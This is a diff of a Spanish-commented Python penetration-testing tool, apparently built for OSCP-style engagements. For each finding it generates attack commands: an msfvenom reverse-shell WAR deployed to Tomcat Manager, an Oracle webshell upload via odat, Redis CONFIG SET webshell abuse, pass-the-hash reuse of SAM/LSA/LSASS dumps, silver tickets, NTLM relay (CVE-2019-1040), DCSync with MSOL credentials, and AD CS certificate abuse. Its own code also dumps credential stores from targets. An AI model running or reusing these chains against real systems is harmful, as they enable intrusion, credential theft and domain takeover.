+        _attach_cmd(res, _hv_f, [_db_dump_cmd(_hv[0], "vuelca la tabla de ALTO VALOR (credenciales/usuarios/secretos) — objetivo directo")])
     if base:
         try:
             outf = Path(base) / f"db_{proto}.txt"
@@ -9503,7 +10575,10 @@ def cc_redis(ip, ports, deep, domain=None):
                 _step(res, f"redis-cli -h {ip} -p {port} PING{_env_pw_note('REDISCLI_AUTH', pw)}", ok, o2,
                       note=f"contraseña por defecto '{pw}'")
                 if ok:
-                    res["findings"].append(("critica", f"Redis {port}: contraseña por defecto '{pw}'"))
+                    _redis_f = f"Redis {port}: contraseña por defecto '{pw}'"
+                    res["findings"].append(("critica", _redis_f))
+                    _attach_cmd(res, _redis_f, [
+                        f"redis-cli -h {ip} -p {port} -a '{pw}'   # INFO; CONFIG GET dir — abuso clásico: CONFIG SET dir/dbfilename + SAVE para escribir webshell o ~/.ssh/authorized_keys"])
                     break
         else:
             _step(res, f"redis-cli -h {ip} -p {port} PING", False, out or "(sin respuesta)")
@@ -9543,7 +10618,10 @@ def cc_oracle(ip, ports, deep, domain=None):
             detected = list(dict.fromkeys(
                 re.findall(r"['\"]?([A-Za-z0-9_$]{1,30})['\"]?\s+is\s+a\s+valid\s+SID", out, re.I)))
             if detected:
-                res["findings"].append(("alta", f"Oracle {port}: SID(s) descubiertos: {', '.join(detected)}"))
+                _osid_f = f"Oracle {port}: SID(s) descubiertos: {', '.join(detected)}"
+                res["findings"].append(("alta", _osid_f))
+                _attach_cmd(res, _osid_f, [
+                    f"odat passwordguesser -s {ip} -p {port} -d {detected[0]}   # prueba cuentas/contraseñas por defecto de Oracle contra el SID descubierto"])
             # 2) credenciales por defecto contra cada SID (odat trae su lista de cuentas)
             for sid in (detected or ["XE", "ORCL", "XEXDB"])[:3]:
                 cmd = ["odat", "passwordguesser", "-s", ip, "-p", str(port), "-d", sid]
@@ -9553,8 +10631,13 @@ def cc_oracle(ip, ports, deep, domain=None):
                 _step(res, shlex.join(cmd), ok, out,
                       note=f"probar cuentas/contraseñas por defecto de Oracle contra el SID {sid}")
                 for u, pw in creds:
-                    res["findings"].append(("critica", f"Oracle {port}: credencial por defecto válida {u}/{pw} (SID {sid})"))
-                    res["next"].append(f"odat utlfile -s {ip} -p {port} -d {sid} -U {u} -P {pw} --sysdba --putFile C:\\\\inetpub\\\\wwwroot shell.aspx ./shell.aspx   # subir webshell")
+                    _ocred_f = f"Oracle {port}: credencial por defecto válida {u}/{pw} (SID {sid})"
+                    res["findings"].append(("critica", _ocred_f))
+                    _ocred_cmd = f"odat utlfile -s {ip} -p {port} -d {sid} -U {u} -P {pw} --sysdba --putFile C:\\\\inetpub\\\\wwwroot shell.aspx ./shell.aspx   # subir webshell"
+                    res["next"].append(_ocred_cmd)
+                    _attach_cmd(res, _ocred_f, [
+                        _ocred_cmd,
+                        f"sqlplus {u}/{pw}@//{ip}:{port}/{sid}   # consola SQL; si es DBA/sysdba: odat para RCE (externaltable/dbmsscheduler)"])
                 if creds:
                     break
     else:
@@ -9576,7 +10659,10 @@ def cc_ipmi(ip, ports, deep, domain=None):
             _step(res, f"ipmitool -I lanplus -H {ip} -U {u} -E chassis status{_env_pw_note('IPMI_PASSWORD', pw)}", ok, out,
                   note=f"probar credencial por defecto {u}/{pw} ({vendor}) por IPMI 2.0")
             if ok:
-                res["findings"].append(("critica", f"IPMI: credencial por defecto {u}/{pw} ({vendor}) válida (chassis status OK)"))
+                _ipmicred_f = f"IPMI: credencial por defecto {u}/{pw} ({vendor}) válida (chassis status OK)"
+                res["findings"].append(("critica", _ipmicred_f))
+                _attach_cmd(res, _ipmicred_f, [
+                    f"ipmitool -I lanplus -H {ip} -U {u} -P '{pw}' user list   # cred válida: lista usuarios del BMC; puedes crear/activar un admin o 'sol activate' para consola serie (acceso físico lógico)"])
                 break
     else:
         res["missing"].append("ipmitool (freeipmi/ipmitool)")
@@ -9602,10 +10688,13 @@ def cc_tomcat(ip, p, deep):
         _step(res, f"GET {url}  (Authorization: Basic {u}:{pw})", ok, f"HTTP {status}",
               note=f"probar {lbl} y CONFIRMAR que carga el Tomcat Manager (no un 200 de error)")
         if ok:
-            res["findings"].append(("critica", f"Tomcat {port}: Manager accesible con {lbl} → desplegar un WAR = RCE"))
-            res["next"].append(
+            _tc_f = f"Tomcat {port}: Manager accesible con {lbl} → desplegar un WAR = RCE"
+            res["findings"].append(("critica", _tc_f))
+            _tc_cmd = (
                 f"msfvenom -p java/jsp_shell_reverse_tcp LHOST=TU_IP LPORT=4444 -f war > r.war ; "
                 f"curl -u {u}:{pw} -T r.war '{base}/manager/text/deploy?path=/r' ; curl {base}/r/")
+            res["next"].append(_tc_cmd)
+            _attach_cmd(res, _tc_f, [_tc_cmd])
             break
     return res
 
@@ -10695,13 +11784,16 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
                         f"SAM: «{acc['user']}» (RID {acc['rid']}) con contraseña vacía — cuenta integrada, "
                         "normalmente DESHABILITADA (sin impacto salvo que alguien la haya activado)"))
                 else:
-                    res["findings"].append(("critica",
-                        f"SAM: «{acc['user']}» (RID {acc['rid']}) tiene la contraseña VACÍA (hash NTLM nulo) — login directo sin contraseña"))
+                    _sam_blank = (f"SAM: «{acc['user']}» (RID {acc['rid']}) tiene la contraseña VACÍA (hash NTLM nulo) — login directo sin contraseña")
+                    res["findings"].append(("critica", _sam_blank))
+                    _attach_cmd(res, _sam_blank, [_loot_reuse_cmd(acc["user"], "", ip, note="contraseña vacía en SAM")])
             else:
-                res["findings"].append(("alta",
-                    f"SAM: hash NTLM de «{acc['user']}» (RID {acc['rid']}): {acc['nt_hash']}"
+                _sam_h = (f"SAM: hash NTLM de «{acc['user']}» (RID {acc['rid']}): {acc['nt_hash']}"
                     + (" — cuenta integrada normalmente deshabilitada; crackeo offline / PtH solo si está activa"
-                       if builtin else " — pass-the-hash o crackeo offline")))
+                       if builtin else " — pass-the-hash o crackeo offline"))
+                res["findings"].append(("alta", _sam_h))
+                if not builtin:
+                    _attach_cmd(res, _sam_h, [_loot_reuse_cmd(acc["user"], acc["nt_hash"], ip, is_hash=True, note="hash NTLM del SAM")])
         # #28: cuentas locales que COMPARTEN el mismo hash NT = MISMA contraseña (reuso) — crackear o
         # hacer PtH de una vale para todas; y suele significar que esa contraseña es la de un admin
         # desplegada por imagen/GPO. Se detecta sobre el SAM ya volcado (dato que ya teníamos).
@@ -10711,8 +11803,10 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
                 _nt_groups.setdefault(acc["nt_hash"].lower(), []).append(acc["user"])
         for _nt, _accs in _nt_groups.items():
             if len(_accs) >= 2:
-                res["findings"].append(("alta", f"SAM: {len(_accs)} cuentas locales comparten el MISMO hash NT "
-                                        f"(misma contraseña, reuso) — {', '.join(sorted(_accs))}: crackear/PtH una vale para todas"))
+                _shared = (f"SAM: {len(_accs)} cuentas locales comparten el MISMO hash NT "
+                           f"(misma contraseña, reuso) — {', '.join(sorted(_accs))}: crackear/PtH una vale para todas")
+                res["findings"].append(("alta", _shared))
+                _attach_cmd(res, _shared, [_loot_reuse_cmd(sorted(_accs)[0], _nt, ip, is_hash=True, note="hash NT compartido (misma clave en varias cuentas)")])
         if pool is not None:   # retroalimentación: cada hash NTLM de SAM vale para pass-the-hash en otros servicios
             for acc in accounts:
                 # NO se reprueba automáticamente: la cuenta de máquina ('$'); el hash de la
@@ -10738,29 +11832,44 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         # 'DOMINIO\\' (nxc infiere el dominio del objetivo; con el prefijo literal el login
         # falla aunque la credencial sea válida); en el informe se muestra la forma completa.
         for user, secret in lsa["creds"]:
-            res["findings"].append(("critica",
-                f"LSA: credencial en texto claro encontrada — «{user}:{secret}»   # probarla en otros servicios (--creds-file)"))
+            _lsa_ct = (f"LSA: credencial en texto claro encontrada — «{user}:{secret}»   # probarla en otros servicios (--creds-file)")
+            res["findings"].append(("critica", _lsa_ct))
+            _attach_cmd(res, _lsa_ct, [_loot_reuse_cmd(user, secret, ip, note="credencial en claro de LSA secrets")])
         if pool is not None:
             for user, secret in lsa["creds"]:
                 bare = re.split(r"[\\/]", user)[-1]   # 'INLANEFREIGHT\\tpetty' → 'tpetty'
                 _pool_add(pool, bare, secret, False)
         # MSCache v2 / DCC2: crackeable offline, NO al pool (no es PtH ni contraseña).
         for user, _dcc in lsa["mscache"]:
-            res["findings"].append(("alta",
-                f"LSA/MSCache: hash DCC2 de «{user}» — crackeable offline con hashcat -m 2100 (no sirve para pass-the-hash)"))
+            _dcc_bare = re.split(r"[\\/]", user)[-1]
+            _dcc_f = (f"LSA/MSCache: hash DCC2 de «{user}» — crackeable offline con hashcat -m 2100 (no sirve para pass-the-hash)")
+            res["findings"].append(("alta", _dcc_f))
+            _attach_cmd(res, _dcc_f, [
+                f"hashcat -m 2100 <hash_DCC2_de_{_dcc_bare}> /usr/share/wordlists/rockyou.txt"
+                "   # DCC2: crackeo offline (nxc guardó los hashes en ~/.nxc/logs/); NO sirve para pass-the-hash"])
         if lsa["mscache"]:
             res["next"].append(
                 "hashcat -m 2100 <hashes_DCC2> /usr/share/wordlists/rockyou.txt   "
                 "# MSCache v2 volcado arriba: crackéalo offline (nxc ya los guardó en ~/.nxc/logs/)")
         # Cuenta de máquina: secretos del propio equipo (silver ticket / PtH de máquina).
         if lsa["machine"]:
-            res["findings"].append(("alta",
-                f"LSA: {len(lsa['machine'])} secreto(s) de la cuenta de máquina volcado(s) (claves Kerberos / "
-                "plain_password_hex / NTLM) — silver ticket o PtH de la cuenta de equipo (ver salida cruda del paso)"))
+            _mach_f = (f"LSA: {len(lsa['machine'])} secreto(s) de la cuenta de máquina volcado(s) (claves Kerberos / "
+                "plain_password_hex / NTLM) — silver ticket o PtH de la cuenta de equipo (ver salida cruda del paso)")
+            res["findings"].append(("alta", _mach_f))
+            _attach_cmd(res, _mach_f, [
+                f"impacket-ticketer -nthash <NTLM_maquina_del_volcado> -domain-sid <SID_dominio> -domain <DOMINIO> "
+                f"-spn cifs/{ip} Administrator   # silver ticket con la clave de la cuenta de máquina (plain_password_hex/NTLM de la salida cruda)"])
         if lsa["dpapi"]:
-            res["findings"].append(("alta", f"LSA: {len(lsa['dpapi'])} clave(s) DPAPI volcada(s) (máquina/usuario) — ver salida cruda del paso"))
+            _dpapi_f = (f"LSA: {len(lsa['dpapi'])} clave(s) DPAPI volcada(s) (máquina/usuario) — ver salida cruda del paso")
+            res["findings"].append(("alta", _dpapi_f))
+            _attach_cmd(res, _dpapi_f, [
+                f"nxc smb {ip} -u USER -p PASS --dpapi   # descifra secretos DPAPI (credenciales de navegador/RDP/Wi-Fi) con la masterkey volcada"])
         if lsa["nlkm"]:
-            res["findings"].append(("alta", "LSA: NL$KM volcada (clave de credenciales de dominio cacheadas)"))
+            _nlkm_f = "LSA: NL$KM volcada (clave de credenciales de dominio cacheadas)"
+            res["findings"].append(("alta", _nlkm_f))
+            _attach_cmd(res, _nlkm_f, [
+                "hashcat -m 2100 <hashes_DCC2> /usr/share/wordlists/rockyou.txt"
+                "   # NL$KM descifra los DCC2 cacheados (ya volcados por --lsa); crackéalos offline"])
 
         # lsassy: volcado de MEMORIA de lsass.exe (método por defecto 'comsvcs' = comsvcs.dll
         # MiniDump). A diferencia de --sam (solo cuentas LOCALES) y --lsa (secretos EN REPOSO:
@@ -10781,11 +11890,13 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
                    "puede fallar limpio con Credential Guard / LSA en modo protegido (RunAsPPL)")
         for user, secret, cred_is_hash in lsassy_creds:
             if cred_is_hash:
-                res["findings"].append(("critica",
-                    f"LSASS: hash de sesión activa — «{user}»: {secret}   # pass-the-hash o crackeo offline"))
+                _ls_f = (f"LSASS: hash de sesión activa — «{user}»: {secret}   # pass-the-hash o crackeo offline")
+                res["findings"].append(("critica", _ls_f))
+                _attach_cmd(res, _ls_f, [_loot_reuse_cmd(user, secret, ip, is_hash=True, note="hash de sesión activa (LSASS)")])
             else:
-                res["findings"].append(("critica",
-                    f"LSASS: credencial en TEXTO CLARO de sesión activa — «{user}:{secret}»   # probarla en otros servicios (--creds-file)"))
+                _ls_f = (f"LSASS: credencial en TEXTO CLARO de sesión activa — «{user}:{secret}»   # probarla en otros servicios (--creds-file)")
+                res["findings"].append(("critica", _ls_f))
+                _attach_cmd(res, _ls_f, [_loot_reuse_cmd(user, secret, ip, note="credencial en claro de sesión activa (LSASS)")])
         if pool is not None:
             for user, secret, cred_is_hash in lsassy_creds:
                 bare = re.split(r"[\\/]", user)[-1]   # 'INLANEFREIGHT\\dadmin' → 'dadmin'
@@ -10817,9 +11928,10 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
                    "si el equipo tiene IIS instalado")
         for user, secret in iis_creds:
             if secret:
-                res["findings"].append(("critica",
-                    f"IIS: credencial en TEXTO CLARO de un Application Pool — «{user}:{secret}»   "
-                    "# probarla en otros servicios (--creds-file)"))
+                _iis_f = (f"IIS: credencial en TEXTO CLARO de un Application Pool — «{user}:{secret}»   "
+                    "# probarla en otros servicios (--creds-file)")
+                res["findings"].append(("critica", _iis_f))
+                _attach_cmd(res, _iis_f, [_loot_reuse_cmd(user, secret, ip, note="credencial del Application Pool de IIS")])
             else:
                 res["findings"].append(("media",
                     f"IIS: Application Pool corre como «{user}» SIN contraseña (cuenta integrada o mal configurada)"))
@@ -10862,17 +11974,19 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         reg_p = reg_w.get("DefaultPassword") or ""
         if reg_u and reg_p:
             _loot_hit = True
-            res["findings"].append(("critica",
-                f"Winlogon: autologon configurado en el registro — «{reg_u}:{reg_p}» (DefaultUserName/DefaultPassword)"))
+            _winl_f = (f"Winlogon: autologon configurado en el registro — «{reg_u}:{reg_p}» (DefaultUserName/DefaultPassword)")
+            res["findings"].append(("critica", _winl_f))
+            _attach_cmd(res, _winl_f, [_loot_reuse_cmd(reg_u, reg_p, ip, note="autologon de Winlogon")])
             if pool is not None:
                 _pool_add(pool, reg_u, reg_p, False)
         # eventlog_creds
         ev_creds = _parse_eventlog_creds(per5["eventlog_creds"])
         for user, pw in ev_creds:
             _loot_hit = True
-            res["findings"].append(("critica",
-                f"EventLog: credencial filtrada en Event ID 4688/Sysmon — «{user}:{pw}» "
-                "(línea de comandos con -u/-p; comprobar también en logs locales)"))
+            _ev_f = (f"EventLog: credencial filtrada en Event ID 4688/Sysmon — «{user}:{pw}» "
+                "(línea de comandos con -u/-p; comprobar también en logs locales)")
+            res["findings"].append(("critica", _ev_f))
+            _attach_cmd(res, _ev_f, [_loot_reuse_cmd(user, pw, ip, note="credencial filtrada en EventLog")])
             if pool is not None:
                 _pool_add(pool, user, pw, False)
         # powershell_history
@@ -10880,61 +11994,76 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         if ps_files:
             _loot_hit = True
             for path, kws in ps_files:
-                res["findings"].append(("alta",
-                    f"PowerShell history ({path}): palabras sensibles [{', '.join(kws)}] — "
-                    "revisa la salida cruda del paso para ver las líneas completas"))
+                _psh_f = (f"PowerShell history ({path}): palabras sensibles [{', '.join(kws)}] — "
+                    "revisa la salida cruda del paso para ver las líneas completas")
+                res["findings"].append(("alta", _psh_f))
+                _attach_cmd(res, _psh_f, [
+                    "grep -iE 'password|passwd| -p |convertto-securestring|net user|ssh |token|apikey|-AsPlainText' "
+                    f"{path}   # las líneas con credenciales ya están en la salida capturada: léelas (ConsoleHost_history.txt)"])
         # veeam
         vcreds = _parse_veeam(per5["veeam"])
         for user, pw, desc in vcreds:
             _loot_hit = True
-            res["findings"].append(("critica",
-                f"Veeam: credencial en DB SQL de Veeam — «{user}:{pw}» ({desc})"))
+            _vm_f = (f"Veeam: credencial en DB SQL de Veeam — «{user}:{pw}» ({desc})")
+            res["findings"].append(("critica", _vm_f))
+            _attach_cmd(res, _vm_f, [_loot_reuse_cmd(user, pw, ip, note="credencial de Veeam (suele ser cuenta de servicio/backup con privilegios)")])
             if pool is not None:
                 _pool_add(pool, user, pw, False)
         # mremoteng
         mcreds = _parse_mremoteng(per5["mremoteng"])
         for user, pw, host_ in mcreds:
             _loot_hit = True
-            res["findings"].append(("critica",
-                f"mRemoteNG: credencial en confCons.xml — «{user}:{pw}»"
-                + (f" (host {host_})" if host_ else "")))
+            _mr_f = (f"mRemoteNG: credencial en confCons.xml — «{user}:{pw}»"
+                + (f" (host {host_})" if host_ else ""))
+            res["findings"].append(("critica", _mr_f))
+            _attach_cmd(res, _mr_f, [_loot_reuse_cmd(user, pw, host_ or ip, note="credencial guardada en mRemoteNG")])
             if pool is not None:
                 _pool_add(pool, user, pw, False)
         # rdcman
         rcreds = _parse_rdcman(per5["rdcman"])
         for user, pw, server in rcreds:
             _loot_hit = True
-            res["findings"].append(("critica",
-                f"RDCMan: credencial en RDCMan.settings — «{user}:{pw}»"
-                + (f" (server {server})" if server else "")))
+            _rd_f = (f"RDCMan: credencial en RDCMan.settings — «{user}:{pw}»"
+                + (f" (server {server})" if server else ""))
+            res["findings"].append(("critica", _rd_f))
+            _attach_cmd(res, _rd_f, [_loot_reuse_cmd(user, pw, server or ip, note="credencial guardada en RDCMan")])
             if pool is not None:
                 _pool_add(pool, user, pw, False)
         # winscp
         wcreds = _parse_winscp(per5["winscp"])
         for sess, host_, user, pw in wcreds:
             _loot_hit = True
-            res["findings"].append(("critica",
-                f"WinSCP: credencial en sesión '{sess}' — «{user}:{pw}»"
-                + (f" (host {host_})" if host_ else "")))
+            _ws_f = (f"WinSCP: credencial en sesión '{sess}' — «{user}:{pw}»"
+                + (f" (host {host_})" if host_ else ""))
+            res["findings"].append(("critica", _ws_f))
+            _attach_cmd(res, _ws_f, [_loot_reuse_cmd(user, pw, host_ or ip, note=f"credencial WinSCP de la sesión '{sess}'")])
             if pool is not None and user and pw:
                 _pool_add(pool, user, pw, False)
         # putty
         psess = _parse_putty_sessions(per5["putty"])
         if psess:
             _loot_hit = True
-            res["findings"].append(("alta",
-                f"PuTTY: {len(psess)} sesión(es) con clave privada SSH descargada(s) a tu máquina — "
+            _pu_name, _pu_host = psess[0][0], psess[0][1]
+            _pu_f = (f"PuTTY: {len(psess)} sesión(es) con clave privada SSH descargada(s) a tu máquina — "
                 + ", ".join(f"{n}@{h}" for n, h, _ in psess[:5])
                 + (" …" if len(psess) > 5 else "")
-                + " (probar con 'ssh -i <ruta-local>' contra el host de cada sesión)"))
+                + " (probar con 'ssh -i <ruta-local>' contra el host de cada sesión)")
+            res["findings"].append(("alta", _pu_f))
+            _attach_cmd(res, _pu_f, [
+                f"ssh -i <ruta-local-clave-{_pu_name}> {_pu_name}@{_pu_host or '<host-de-la-sesión>'}"
+                "   # clave privada PuTTY ya descargada: úsala contra el host de esa sesión (chmod 600 primero)"])
         # keepass_discover: proceso encontrado = precondición de keepass_trigger (paso MANUAL)
         kp = _parse_keepass_discover(per5["keepass_discover"])
         kp_running = bool(kp["processes"])
         if kp["files"]:
             _loot_hit = True
-            res["findings"].append(("alta",
-                f"KeePass: {len(kp['files'])} fichero(s) encontrado(s) (KDBX/config) — "
-                + ", ".join(kp["files"][:3]) + (" …" if len(kp["files"]) > 3 else "")))
+            _kpf0 = next((f for f in kp["files"] if f.lower().endswith(".kdbx")), kp["files"][0])
+            _kp_files_f = (f"KeePass: {len(kp['files'])} fichero(s) encontrado(s) (KDBX/config) — "
+                + ", ".join(kp["files"][:3]) + (" …" if len(kp["files"]) > 3 else ""))
+            res["findings"].append(("alta", _kp_files_f))
+            _attach_cmd(res, _kp_files_f, [
+                f"keepass2john {_kpf0} > kp.hash && hashcat -m 13400 kp.hash /usr/share/wordlists/rockyou.txt"
+                "   # descarga el .kdbx y crackea la clave maestra offline (si no hay keyfile/Windows-account)"])
         if kp_running:
             _loot_hit = True
             proc_users = sorted({pu for _, _, pu in kp["processes"]})
@@ -11026,9 +12155,12 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         n1 = _parse_ntlmv1(per6["ntlmv1"])
         if n1 is True:
             _det_hit = True
-            res["findings"].append(("alta",
-                "NTLMv1 habilitado (lmcompatibilitylevel < 3) — hashes crackeables con DES (crack.sh en segundos). "
-                "Relay/Responder con --lm force NTLMv1 → cracker offline"))
+            _n1_f = ("NTLMv1 habilitado (lmcompatibilitylevel < 3) — hashes crackeables con DES (crack.sh en segundos). "
+                "Relay/Responder con --lm force NTLMv1 → cracker offline")
+            res["findings"].append(("alta", _n1_f))
+            _attach_cmd(res, _n1_f, [
+                "sudo responder -I <iface> --lm   # fuerza NTLMv1; luego coacciona al equipo (PrinterBug/PetitPotam) para capturar su Net-NTLMv1",
+                "# sube el Net-NTLMv1 capturado a https://crack.sh/ (NTHASH:... en segundos con las rainbow tables DES) → hash NT para PtH"])
         # Spooler (precondición de PrinterBug / coerción NTLM)
         sp = _parse_spooler(per6["spooler"])
         if sp is True:
@@ -11052,14 +12184,20 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         # CVE-2019-1040 (NTLM MIC removal)
         if _parse_remove_mic(per6["remove-mic"]):
             _det_hit = True
-            res["findings"].append(("alta",
-                "CVE-2019-1040 (NTLM MIC removal): host potencialmente vulnerable — vector de relay NTLM sin signing. "
-                "Revisar con impacket-ntlmrelayx --remove-mic"))
+            _mic_f = ("CVE-2019-1040 (NTLM MIC removal): host potencialmente vulnerable — vector de relay NTLM sin signing. "
+                "Revisar con impacket-ntlmrelayx --remove-mic")
+            res["findings"].append(("alta", _mic_f))
+            _attach_cmd(res, _mic_f, [
+                f"impacket-ntlmrelayx -t ldap://<DC> --remove-mic --escalate-user <usuario_controlado> -smb2support   "
+                f"# CVE-2019-1040: coacciona a {ip} (PetitPotam/PrinterBug) y relaya a LDAP para RBCD → toma del equipo (paso MANUAL)"])
         # enum_cve
         cves = _parse_enum_cve(per6["enum_cve"])
         for cve, msg in cves:
             _det_hit = True
-            res["findings"].append(("alta", f"{cve}: {msg} — confirmar si aplica a este build de Windows"))
+            _ecve_f = f"{cve}: {msg} — confirmar si aplica a este build de Windows"
+            res["findings"].append(("alta", _ecve_f))
+            _attach_cmd(res, _ecve_f, [
+                f"searchsploit --cve {cve}   # ¿hay PoC local para esta CVE? confirma la versión/build EXACTA de Windows (systeminfo / nxc --os) antes de lanzar nada"])
         # enum_av
         avs = _parse_enum_av(per6["enum_av"])
         if avs:
@@ -11070,8 +12208,11 @@ def _dump_sam_lsa(res, nxc, ip, u, p, port=None, dp=None, local_auth=False, is_h
         if msol_lines:
             _det_hit = True
             for ln in msol_lines:
-                res["findings"].append(("critica",
-                    f"MSOL/Entra ID Sync: credencial en claro extraída del localDB del Sync Server — «{ln}»"))
+                _msol_f = (f"MSOL/Entra ID Sync: credencial en claro extraída del localDB del Sync Server — «{ln}»")
+                res["findings"].append(("critica", _msol_f))
+                _attach_cmd(res, _msol_f, [
+                    "impacket-secretsdump -just-dc '<DOMINIO>/MSOL_xxxxxx:<pass>'@<DC_IP>   "
+                    "# la cuenta MSOL_ de sincronización tiene derechos de DCSync → vuelca TODOS los hashes del dominio (game over)"])
         res["steps"][-1]["ok"] = _det_hit
     finally:
         if pw_file:
@@ -11605,9 +12746,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                           note=f"{label}: contraseñas que quedaron en SYSVOL cifradas con la clave AES PÚBLICA "
                                "de MS14-025 — SOLO LECTURA, descifra sin escribir nada")
                     if hit:
-                        res["findings"].append(("alta",
-                            f"SMB (cred {u}): {label} — contraseña recuperada de SYSVOL (revisa la salida "
-                            f"cruda del paso '-M {mod}')"))
+                        _sysvol_f = (f"SMB (cred {u}): {label} — contraseña recuperada de SYSVOL (revisa la salida "
+                            f"cruda del paso '-M {mod}')")
+                        res["findings"].append(("alta", _sysvol_f))
+                        _attach_cmd(res, _sysvol_f, [
+                            f"{nxc} smb {ip} {shown_auth} -M {mod} | grep -iE 'username|password|Found'"
+                            "   # lee la credencial YA descifrada de SYSVOL (clave AES pública MS14-025) y reutilízala en otros servicios"])
                 # noPac / "Sam the Admin" (CVE-2021-42278 + CVE-2021-42287): con CUALQUIER cuenta
                 # de dominio válida (no hace falta admin) nxc pide un TGT con y sin PAC y compara
                 # tamaños — si el DC no valida bien el nombre de la máquina (machineAccountQuota
@@ -11975,9 +13119,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             _step(res, f"{nxc} ldap {ip} {shown_auth} -M get-desc-users", desc_hit, mask(out),
                   note="busca contraseñas en el campo 'description' de las cuentas de usuario (fallo de higiene clásico en AD)")
             if desc_hit:
-                res["findings"].append(("alta",
-                    f"LDAP (cred {u}): la descripción de algún usuario podría contener una contraseña — "
-                    "revisa la salida cruda del paso 'get-desc-users'"))
+                _ldescc_f = (f"LDAP (cred {u}): la descripción de algún usuario podría contener una contraseña — "
+                    "revisa la salida cruda del paso 'get-desc-users'")
+                res["findings"].append(("alta", _ldescc_f))
+                _attach_cmd(res, _ldescc_f, [
+                    f"{nxc} ldap {ip} {shown_auth} -M get-desc-users | grep -iE 'pass|pwd|cred|clave'"
+                    "   # la contraseña suele estar LITERAL en el campo description; léela y pruébala en otros servicios"])
             # ── Lote LDAP (OSCP-safe, SOLO LECTURA): atributos filtrados + recon de AD ──
             # Batched igual que los lotes SMB. Módulos: dump-computers (FQDN+OS de TODOS los
             # equipos), get-info-users ('info' puede contener contraseñas), get-userPassword /
@@ -12152,21 +13299,49 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 # /proc/<pid>/cmdline durante esos segundos), inevitable con la interfaz de
                 # certipy. Sale en claro por defecto en lo que queda GUARDADO
                 # (informe/commands.log), enmascarable con --hide-secrets.
+                # -ns {ip}: el host de la CA puede no resolver por el DNS del atacante — apuntar al
+                # DC (que suele ser el DNS de AD) hace que certipy resuelva el nombre de la CA. Si la
+                # CA fuerza channel binding/LDAPS y la consulta falla, se reintenta A MANO con
+                # '-ldap-scheme ldap'/'-ldap-channel-binding' (no lo cambiamos aquí para no romper el
+                # caso común). Sigue siendo SOLO LECTURA.
                 rc, out = _run_capture_retry(
                     [certipy, "find", "-u", f"{u}@{domain}"] + auth_c +
-                    ["-dc-ip", ip, "-vulnerable", "-stdout", "-silent"], timeout=120, quiet=True)
-                cshown = f"certipy find -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -vulnerable -stdout"
+                    ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout", "-silent"], timeout=120, quiet=True)
+                cshown = f"certipy find -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ns {ip} -vulnerable -stdout"
                 _step(res, cshown, rc == 0, mask(out),
-                      note="AD CS: plantillas de certificados vulnerables (ESC1-8) vía LDAP, sin escribir nada")
-                escs = sorted(set(re.findall(r"ESC\d+", out or "")))
+                      note="AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada")
+                # G1: saca los nombres REALES de CA/plantilla de la salida para rellenar el 'certipy
+                # req' en vez de placeholders (si no los hay, cae a CA_NAME/TEMPLATE con aviso).
+                _pcf = _parse_certipy_find(out)
+                escs = _pcf["escs"]
+                _ca0 = shlex.quote(_pcf["cas"][0]) if _pcf["cas"] else "CA_NAME"
+                _tpl0 = shlex.quote(_pcf["templates"][0]) if _pcf["templates"] else "TEMPLATE"
+                _got_names = bool(_pcf["cas"] and _pcf["templates"])
+                _sub_note = ("" if _got_names
+                             else " — sustituye CA_NAME/TEMPLATE por los nombres reales de la salida de 'certipy find'")
                 if escs:
-                    res["findings"].append(("critica",
+                    _adcs_crit = (
                         f"AD CS: plantilla(s) vulnerable(s) {', '.join(escs)} — revisa la salida cruda de 'certipy "
-                        "find'; 'certipy req' pide el certificado de la plantilla afectada (paso MANUAL, no se encadena solo)"))
+                        "find'; 'certipy req' pide el certificado de la plantilla afectada (paso MANUAL, no se encadena solo)")
+                    res["findings"].append(("critica", _adcs_crit))
+                    # G1+G2: el paso CONCRETO que explota ESTE hallazgo (certipy req con los nombres
+                    # reales → certipy auth con el .pfx emitido), vinculado con _attach_cmd para que
+                    # quick_wins muestre ESTA cadena y no los primeros-N genéricos del pool LDAP.
+                    _req_cmd = (
+                        f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                        f"-dc-ip {ip}   # pide el certificado de la plantilla vulnerable ({escs[0]}){_sub_note} (paso MANUAL)")
+                    # certipy nombra el .pfx según el UPN/usuario que lo pidió; con él, el hash NT
+                    # (UnPAC-the-hash) o un TGT de esa identidad.
+                    _auth_cmd = (
+                        f"certipy auth -pfx {shlex.quote((u or 'user'))}.pfx -dc-ip {ip}   # tras 'certipy req': usa "
+                        "el .pfx emitido para el hash NT (UnPAC-the-hash) o un TGT de esa identidad (paso MANUAL)")
+                    _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
+                    # G5: variante -json/-enabled/-hide-admins para revisar a mano ESCs que el filtro
+                    # -vulnerable no marque (menos ruido: solo plantillas habilitadas, sin solo-admin).
                     res["next"].append(
-                        f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca CA_NAME -template TEMPLATE "
-                        f"-dc-ip {ip}   # pide el certificado de la plantilla vulnerable ({escs[0]}) — sustituye "
-                        "CA_NAME/TEMPLATE por los nombres reales de la salida de 'certipy find' (paso MANUAL)")
